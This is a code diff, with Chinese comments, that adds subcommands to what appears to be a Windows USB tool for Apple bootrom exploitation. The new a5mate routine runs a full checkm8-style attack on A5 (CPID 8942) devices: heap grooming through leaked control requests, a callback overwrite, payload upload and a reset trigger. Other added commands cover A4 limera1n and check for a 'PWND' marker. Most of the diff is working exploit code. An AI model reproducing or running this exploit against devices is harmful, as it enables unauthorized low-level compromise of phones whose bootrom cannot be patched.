+    ioctl(IMAG_XHCI_PORT, die, sizeof(die), NULL, 0, NULL);
+    Sleep(300);
+    read_serial(ser, sizeof(ser));
+    printf("  dev: %s\n", ser[0] ? ser : "(读不到)");
+    if (!strstr(ser, "CPID:8942")) { printf("  不是 8942，停手\n"); return 1; }
+    if (strstr(ser, "PWND:[")) { printf("  已经 pwned\n"); return 0; }
+
+    /* 对齐 Arduino/a5mate：保持地址 0（BSR=1）、传输后不 Reset EP（保 toggle） */
+    {
+        unsigned long f = 1, v = 1;
+        ioctl(IMAG_XHCI_SETFLAGS, &f, sizeof(f), NULL, 0, NULL);
+        ioctl(IMAG_XHCI_SETBSR, &v, sizeof(v), NULL, 0, NULL);
+    }
+
+    /* ---- 1. halt(02/03) + 620 x leak + no_leak ----
+       12-23/24 实测：halt 必须走同步（STALL -> cc=6）；改成 raw noStatus 会得到
+       cc=27 并把 EP0 弄脏，后面的 no_leak / GET_STATUS 全变 0xFFFF0020 超时。 */
+    printf("[1] halt + %d leak + no_leak\n", leaks);
+    do_ctrl_out(0x02, 3, 0, 0x80, 0, NULL, &cc);
+    printf("  halt(02/03) cc=%lu\n", cc);
+
+    if (!noRebuild) {
+        /* STALL 后 EP0 在主机侧停在 Halted；重建 slot（纯主机侧，不发总线复位） */
+        unsigned long d6[2] = { 0, 0 };
+        int r = ioctl(IMAG_XHCI_REBUILD, NULL, 0, d6, sizeof(d6), NULL);
+        printf("  rebuild rc=%d slot=%lu\n", r, d6[0]);
+        Sleep(200);
+    }
+
+    {
+        int nost = getenv("A5MATE_LEAK_NOSTATUS") != NULL;
+        int n1 = 0, nstop = 0, nshort = 0, nother = 0;
+        if (nost) { g_asyncNoStatus = 1; g_asyncDataLen = 64; g_asyncSetupDelay = 0; }
+        else      { g_asyncSetupDelay = gap; }
+        for (i = 0; i < leaks; i++) {
+            sent = 0;
+            cc = async_ctrl(0x80, 6, 0x0304, 0x040A, 0x80, NULL, 1500, &sent);
+            if (cc == 1) n1++;
+            else if (cc == 26) nstop++;
+            else if (cc == 13) nshort++;
+            else nother++;
+            if ((i % 200) == 199)
+                printf("  leak %d/%d（数据 %d stopped %d short %d 其它 %d）\n",
+                       i + 1, leaks, n1, nstop, nshort, nother);
+        }
+        printf("  leak 完成：数据 %d stopped %d short %d 其它 %d\n", n1, nstop, nshort, nother);
+        g_asyncSetupDelay = 0; g_asyncNoStatus = 0; g_asyncDataLen = 0;
+    }
+
+    /* no_leak: 半截 GET_DESCRIPTOR(0x81)（64B IN，不补 status）-> 请求留在队列 */
+    g_asyncDataLen = 64; g_asyncSetupDelay = 0; g_asyncNoStatus = 1;
+    cc = async_ctrl(0x80, 6, 0x0304, 0x040A, 0x81, NULL, padWait, &sent);
+    g_asyncDataLen = 0; g_asyncNoStatus = 0;
+    printf("  no_leak cc=%lu sent=%lu\n", cc, sent);
+
+    /* ---- 2. USB reset（heap_feng_shui -> set_global_state） ---- */
+    ioctl(IMAG_XHCI_PORT, die, sizeof(die), NULL, 0, NULL);
+    Sleep((DWORD)rst1);
+
+    /* ---- 3. set global state ----
+       12-18~12-24 实机验证：同步 21/01 w=0x40 d=0x40 + ZLP + GET_STATUS×2
+       把状态 5 -> 6 -> 7 -> 8；raw noStatus 之后同步传输会 0xFFFF0020 超时。 */
+    printf("[2] global state\n");
+    memset(data, 0xCC, 0x80);
+    do_ctrl_out_ex(0x21, 1, 0, 0, 0x40, data, 0x40, 1500, &cc);
+    printf("  21/01 w=0x40 cc=%lu\n", cc);
+    do_ctrl_out(0x21, 1, 0, 0, 0, NULL, &cc);
+    printf("  zlp cc=%lu\n", cc);
+    ZeroMemory(buf, sizeof(buf));
+    do_ctrl(0xA1, 3, 0, 0, 6, buf, &cc);
+    printf("  gs1 cc=%lu state=%u\n", cc, buf[4]);
+    ZeroMemory(buf, sizeof(buf));
+    do_ctrl(0xA1, 3, 0, 0, 6, buf, &cc);
+    printf("  gs2 cc=%lu state=%u\n", cc, buf[4]);
+
+    /* 大包：21/01 w=0x680，只发 25 包 = 0x640（无 status）-> 复位打断 */
+    memset(data, 0xCC, sizeof(data));
+    cc = submit_ctrl(0x21, 1, 0, 0, 0x680, data, 0x640);
+    printf("  big submit cc=%lu\n", cc);
+    Sleep(60);
+
+    /* ---- 4. USB reset：DFU 退出 -> boot 解析 -> 重入，等重枚举 ----
+       a5mate reset_default：SecureROM 退出时会短暂 detach，观察重挂后等 200ms
+       再发一次总线复位（仿真里 reset3 也做了同样的第二次复位）。 */
+    ioctl(IMAG_XHCI_PORT, die, sizeof(die), NULL, 0, NULL);
+    Sleep((DWORD)rst2);
+    if (!getenv("A5MATE_NO_RESET2B")) {
+        ioctl(IMAG_XHCI_PORT, die, sizeof(die), NULL, 0, NULL);
+        Sleep(rst1);
+    }
+
+    /* ---- 5. heap occupation ---- */
+    if (!getenv("A5MATE_SKIP_STAGE3")) {
+        printf("[3] heap occupation\n");
+        g_asyncDataLen = 64; g_asyncSetupDelay = 0; g_asyncNoStatus = 1;
+        cc = async_ctrl(0x80, 6, 0x0304, 0x040A, 0x81, NULL, padWait, &sent);
+        g_asyncDataLen = 0; g_asyncNoStatus = 0;
+        printf("  no_leak2 cc=%lu sent=%lu\n", cc, sent);
+
+        {
+            static unsigned char ovr_buf[0x40];
+            memcpy(ovr_buf, g_a5_overwrite, 0x40);
+            if (getenv("A5MATE_OVR_RET")) {
+                /* callback 指到 ROM 里一条 thumb bx lr (0x2E5C|1)：无害返回，
+                   只验证 overwrite 是否写中活着的请求对象 */
+                ovr_buf[0x34] = 0x5D; ovr_buf[0x35] = 0x2E; ovr_buf[0x36] = 0x00; ovr_buf[0x37] = 0x00;
+                printf("  [A5MATE_OVR_RET] callback -> 0x00002E5D (bx lr)\n");
+            }
+            g_asyncDataLen = 0x40; g_asyncNoStatus = 1;
+            cc = async_ctrl(0x00, 0, 0, 0, 0x40, ovr_buf, 1500, &sent);
+        }
+        g_asyncDataLen = 0; g_asyncNoStatus = 0;
+        printf("  overwrite sent=%lu cc=%lu resid=0x%lX\n", sent, cc, g_lastResid);
+
+        if (!getenv("A5MATE_SKIP_PAYLOAD") && getenv("A5MATE_MARKER")) {
+            g_asyncDataLen = 0x40; g_asyncNoStatus = 1;
+            cc = async_ctrl(0x21, 1, 0, 0, 0x40, g_a5_marker64, 6000, &sent);
+            g_asyncDataLen = 0; g_asyncNoStatus = 0;
+            printf("  marker sent=%lu cc=%lu resid=0x%lX\n", sent, cc, g_lastResid);
+        } else if (!getenv("A5MATE_SKIP_PAYLOAD")) {
+            if (getenv("A5MATE_SYNC_PAYLOAD")) {
+                /* 跟 stage2 的 dn64 一样走带 status 阶段的同步控制写 */
+                static unsigned char sdata[0x1000];
+                memset(sdata, 0xCC, sizeof(sdata));
+                memcpy(sdata, payload, 640);
+                cc = 0;
+                do_ctrl_out_ex(0x21, 1, 0, 0, 0x280, sdata, 640, 3000, &cc);
+                printf("  payload(sync/status) cc=%lu\n", cc);
+            } else {
+                g_asyncDataLen = 640; g_asyncNoStatus = 1;
+                cc = async_ctrl(0x21, 1, 0, 0, 0x280, payload, 6000, &sent);
+                g_asyncDataLen = 0; g_asyncNoStatus = 0;
+                printf("  payload sent=%lu cc=%lu resid=0x%lX\n", sent, cc, g_lastResid);
+            }
+        } else {
+            printf("  [A5MATE_SKIP_PAYLOAD] 跳过 payload（只 overwrite 就触发）\n");
+        }
+        if (getenv("A5MATE_STATE_CHECK")) {
+            /* raw 异步读 GET_STATUS（同步 do_ctrl 在 raw 传输之后会 0xFFFF0020 超时）：
+               DFU 处理器会把 6 字节状态写进 io_buf 并经 0x7608 排一个 0x80 IN 请求。 */
+            g_asyncDataLen = 6; g_asyncSetupDelay = 0; g_asyncNoStatus = 1;
+            cc = async_ctrl(0xA1, 3, 0, 0, 6, NULL, 1500, &sent);
+            g_asyncDataLen = 0; g_asyncNoStatus = 0;
+            printf("  [STATE_CHECK] raw GET_STATUS cc=%lu sent=%lu data=%02X %02X %02X %02X %02X %02X state=%u\n",
+                   cc, sent, g_a5LastData[0], g_a5LastData[1], g_a5LastData[2],
+                   g_a5LastData[3], g_a5LastData[4], g_a5LastData[5], g_a5LastData[4]);
+            return 7;   /* 探针模式：不触发复位，保留设备 */
+        }
+    } else {
+        printf("[3] [A5MATE_SKIP_STAGE3] 跳过整个 stage3（不 no_leak2/overwrite/payload）直接触发\n");
+    }
+
+    /* ---- 6. 触发：USB 复位 -> 取消 EP0 挂起请求 -> 被改写的 callback ---- */
+    ioctl(IMAG_XHCI_PORT, die, sizeof(die), NULL, 0, NULL);
+    Sleep(300);
+
+    if (getenv("A5MATE_NO_POST_READ")) {
+        /* 触发后不要自动读串号：标记类实验里 iSerialNumber 可能被改成不存在的槽位，
+           再去请求那个字符串描述符会把设备弄挂，后面 pwnchk 连 dd 都读不到。 */
+        printf("  [A5MATE_NO_POST_READ] 触发后不读串号，直接返回\n");
+        return 7;
+    }
+    for (i = 0; i < 3; i++) {
+        ZeroMemory(ser, sizeof(ser));
+        read_serial(ser, sizeof(ser));
+        if (strstr(ser, "PWND")) { printf("  >>> PWND OK: %s\n", ser); return 0; }
+        if (ser[0]) break;
+        Sleep(150);
+    }
+    printf("  after trigger: %s\n", ser[0] ? ser : "(读不到)");
+    return 7;
 }
 
 /* a5try <port>：单次尝试（独立进程）。K/P 由 A5X_TRY_K / A5X_TRY_P 给。
@@ -4963,6 +5443,9 @@ int main(int argc, char **argv)
     }
 
     /* a5x <port>：checkm8-a5 一比一复刻 */
+    if (argc > 2 && strcmp(argv[1], "a5mate") == 0) {
+        return a5mate_cmd(strtoul(argv[2], NULL, 0));
+    }
     if (argc > 2 && strcmp(argv[1], "a5x") == 0) {
         return a5x_pwn(strtoul(argv[2], NULL, 0));
     }
@@ -5007,6 +5490,17 @@ int main(int argc, char **argv)
     /* a7 <port>：直接跑 A7 流程，跳过自动检测（调试用） */
     if (argc > 2 && strcmp(argv[1], "a7") == 0) {
         return a7_pwn(strtoul(argv[2], NULL, 0), (argc > 3) ? atoi(argv[3]) : 0, (argc > 4) ? atoi(argv[4]) : 0);
+    }
+
+    /* a4win <port>：A4 limera1n 0x800 传输窗口测量 */
+    if (argc > 1 && strcmp(argv[1], "a4win") == 0) {
+        return a4win_cmd((argc > 2) ? strtoul(argv[2], NULL, 0) : 1);
+    }
+
+    /* a4pwn <port> [abortUs]：A4（8930/574.4）limera1n，xHCI 精确中止 */
+    if (argc > 2 && strcmp(argv[1], "a4pwn") == 0) {
+        return a4pwn_cmd(strtoul(argv[2], NULL, 0),
+                         (argc > 3) ? strtoul(argv[3], NULL, 0) : 600);
     }
 
     /* a8/a9/a10/a11/apwn <port>：gaster checkm8 官方四阶段（按串号 CPID 自动选配置） */
@@ -5342,6 +5836,46 @@ int main(int argc, char **argv)
         return 0;
     }
 
+    /* a5str <port>：反复（8 次）读 dd + idx4 串号描述符，打印每次的 b0/b1/文本，
+       用来判断“半活”状态下响应是否整体滞后一拍。 */
+    if (argc > 1 && strcmp(argv[1], "a5str") == 0) {
+        int port = (argc > 2) ? atoi(argv[2]) : 1;
+        ULONG die[2];
+        DWORD g = 0;
+        unsigned long cc = 0, bsr = 1;
+        unsigned char dd[32];
+        static unsigned char sd[512];
+        char txt[300];
+        int i;
+
+        ioctl(IMAG_XHCI_SETBSR, &bsr, sizeof(bsr), NULL, 0, NULL);
+        die[0] = (ULONG)port; die[1] = 0x103;
+
+        for (i = 0; i < 8; i++) {
+            ioctl(IMAG_XHCI_PORT, die, sizeof(die), NULL, 0, &g);
+            Sleep(80);
+            ZeroMemory(dd, sizeof(dd));
+            cc = 0;
+            do_ctrl(0x80, 6, 0x0100, 0, 18, dd, &cc);
+            printf("[%d] dd  cc=%lu b0=%02X b1=%02X iSerial=%u\n", i, cc, dd[0], dd[1], dd[16]);
+            ZeroMemory(sd, sizeof(sd));
+            cc = 0;
+            do_ctrl(0x80, 6, 0x0304, 0x040A, 0x40, sd, &cc);
+            txt[0] = 0;
+            if (sd[0] > 2 && sd[1] == 0x03) {
+                int n = sd[0], o = 0, q;
+                for (q = 2; q < n && q < 0x40 && o < 290; q += 2) {
+                    unsigned short ch = (unsigned short)(sd[q] | (sd[q + 1] << 8));
+                    txt[o++] = (ch < 128) ? (char)ch : '?';
+                }
+                txt[o] = 0;
+            }
+            printf("[%d] str cc=%lu b0=%02X b1=%02X txt=[%s]\n", i, cc, sd[0], sd[1], txt);
+            Sleep(40);
+        }
+        return 0;
+    }
+
     /* pwnchk <port>：复位后带重试地读设备描述符 → iSerialNumber → 字符串描述符，
        并扫描 1..10 号字符串描述符找 "PWND" 标记。checkm8 的 payload 成功后会把
        iSerialNumber 改指向新建的描述符，所以不能像 a5re 那样写死 index 4。 */
@@ -5406,6 +5940,30 @@ int main(int argc, char **argv)
                 txt[o] = 0;
             }
             printf("pwnchk: idx=%d len=%u txt=[%s]\n", idx, (unsigned)sd[0], txt);
+            /* 只读了前 64B：A9 的串号描述符 226B，PWND 在尾部。长度大于 0x40 时
+               再用 wLength=255 整条读一遍（A9 支持；A5 的 166B 此前实测 255 会空手，
+               这里只是补充探测，失败不影响上面 64B 的结果）。 */
+            if (sd[0] > 0x40) {
+                unsigned long c4 = 0;
+                unsigned short lv = 0;
+                ZeroMemory(sd, sizeof(sd));
+                do_ctrl(0x80, 6, wv, 0x040A, 255, sd, &c4);
+                if (sd[0] > 2 && sd[1] == 0x03) lv = 0x040A;
+                if (!(sd[0] > 2 && sd[1] == 0x03)) {
+                    ZeroMemory(sd, sizeof(sd));
+                    do_ctrl(0x80, 6, wv, 0x0409, 255, sd, &c4);
+                    if (sd[0] > 2 && sd[1] == 0x03) lv = 0x0409;
+                }
+                if (sd[0] > 2 && sd[1] == 0x03) {
+                    int n2 = sd[0], o2 = 0, q2;
+                    for (q2 = 2; q2 < n2 && q2 < 255 && o2 < 290; q2 += 2) {
+                        unsigned short ch = (unsigned short)(sd[q2] | (sd[q2 + 1] << 8));
+                        txt[o2++] = (ch < 128) ? (char)ch : '?';
+                    }
+                    txt[o2] = 0;
+                    printf("pwnchk: idx=%d full(lang %04X) len=%u txt=[%s]\n", idx, lv, (unsigned)sd[0], txt);
+                }
+            }
             if (strstr(txt, "PWND")) found = 1;
         }
         printf("pwnchk: %s\n", found ? "==> FOUND PWND" : "==> no PWND marker");
